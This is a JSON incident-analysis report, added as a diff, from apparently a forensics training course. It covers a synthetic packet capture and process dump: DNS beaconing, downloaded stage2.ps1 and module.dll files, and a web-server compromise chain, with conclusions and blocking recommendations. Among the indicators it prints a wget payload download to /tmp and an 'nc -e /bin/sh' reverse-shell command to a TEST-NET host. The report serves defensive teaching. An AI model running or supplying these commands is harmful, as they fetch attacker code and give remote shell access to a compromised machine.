@@ -1,0 +1,132 @@
+{
+  "source": {
+    "pcap": "data/training2.pcap",
+    "packets": 93,
+    "generator": "учебный генератор ноутбука курса (struct, TEST-NET, *.test)",
+    "process_data": "демо-набор курса (аналог вывода Volatility pslist/netscan)",
+    "pyshark_used": true
+  },
+  "method": "pyshark/tshark + pandas; запасной путь — мини-парсер pcap на чистом Python",
+  "artifacts": {
+    "processes_suspicious": [
+      {
+        "PID": 2301,
+        "PPID": 1788,
+        "PCOMM": "apache2",
+        "COMM": "sh",
+        "START": "2024-03-01T11:42:31",
+        "ARGS": "sh -c id; uname -a; wget http://203.0.113.50/k -O /tmp/.x/kworker",
+        "REASON": "shell/net utility spawned by web server; started from /tmp, /dev/shm or hidden dir"
+      },
+      {
+        "PID": 2310,
+        "PPID": 2301,
+        "PCOMM": "sh",
+        "COMM": "kworker",
+        "START": "2024-03-01T11:43:20",
+        "ARGS": "/tmp/.x/kworker -c 198.51.100.23:8080",
+        "REASON": "started from /tmp, /dev/shm or hidden dir"
+      }
+    ],
+    "connections_suspicious": [
+      {
+        "PID": 1204,
+        "COMM": "sshd",
+        "PROTO": "TCP",
+        "LADDR": "10.0.0.5",
+        "LPORT": 22,
+        "RADDR": "192.0.2.10",
+        "RPORT": 51544,
+        "STATE": "ESTABLISHED",
+        "ARGS": "sshd: admin [priv]"
+      },
+      {
+        "PID": 1788,
+        "COMM": "apache2",
+        "PROTO": "TCP",
+        "LADDR": "10.0.0.5",
+        "LPORT": 80,
+        "RADDR": "192.0.2.77",
+        "RPORT": 40122,
+        "STATE": "ESTABLISHED",
+        "ARGS": "/usr/sbin/apache2 -k start"
+      },
+      {
+        "PID": 2305,
+        "COMM": "nc",
+        "PROTO": "TCP",
+        "LADDR": "10.0.0.5",
+        "LPORT": 52311,
+        "RADDR": "203.0.113.50",
+        "RPORT": 4444,
+        "STATE": "ESTABLISHED",
+        "ARGS": "nc -e /bin/sh 203.0.113.50 4444"
+      },
+      {
+        "PID": 2310,
+        "COMM": "kworker",
+        "PROTO": "TCP",
+        "LADDR": "10.0.0.5",
+        "LPORT": 52390,
+        "RADDR": "198.51.100.23",
+        "RPORT": 8080,
+        "STATE": "ESTABLISHED",
+        "ARGS": "/tmp/.x/kworker -c 198.51.100.23:8080"
+      }
+    ],
+    "domains": [
+      {
+        "domain": "cdn-sync.test",
+        "queries": 40,
+        "uniq_sub": 40,
+        "avg_len": 36.0,
+        "avg_entropy": 3.78,
+        "suspicious": true
+      },
+      {
+        "domain": "example.test",
+        "queries": 35,
+        "uniq_sub": 2,
+        "avg_len": 16.29,
+        "avg_entropy": 0.57,
+        "suspicious": false
+      }
+    ],
+    "downloaded_files": [
+      {
+        "uri": "/stage2.ps1",
+        "size": 557,
+        "sha256": "59966a39d28b5164b80e3ea349c170d41d1878b625e070ecb5217fb33e2cf436",
+        "is_pe": false,
+        "file": "extracted/stage2.ps1"
+      },
+      {
+        "uri": "/module.dll",
+        "size": 194,
+        "sha256": "27fc43b746664ca426b58f738c308749b6fa61a8222cf136edf082d80ced56d1",
+        "is_pe": true,
+        "file": "extracted/module.dll"
+      }
+    ]
+  },
+  "iocs_from_script": {
+    "ipv4": [
+      "198.51.100.77"
+    ],
+    "url": [
+      "http://198.51.100.77:8080/update.dll"
+    ],
+    "winpath": [
+      "C:\\Windows\\System32\\svchost.exe"
+    ],
+    "binary": [
+      "svchost.exe",
+      "update.dll"
+    ],
+    "keywords": [
+      "start-process"
+    ]
+  },
+  "conclusions": "Хост 10.0.0.15 регулярно (каждые ~3 секунды пачкой) слал DGA-подобные поддомены на cdn-sync.test — похоже на C2/beaconing. По HTTP скачаны stage2.ps1 (обфусцированный PowerShell) и module.dll (сигнатура MZ = PE). Из-под веб-сервера запущены sh/nc, есть процесс из /tmp/.x (мнимое имя kworker) с внешним соединением на нестандартный порт 8080 — цепочка веб-эксплуатация -> загрузка staged-полезной нагрузки -> C2.",
+  "recommendations": "Заблокировать домен cdn-sync.test и IP 203.0.113.50, 198.51.100.23; сохранить извлечённые образцы с SHA-256 для песочницы; проверить веб-сервер apache2 на вектор эксплуатации; включить детальное логирование DNS для хоста 10.0.0.15."
+}
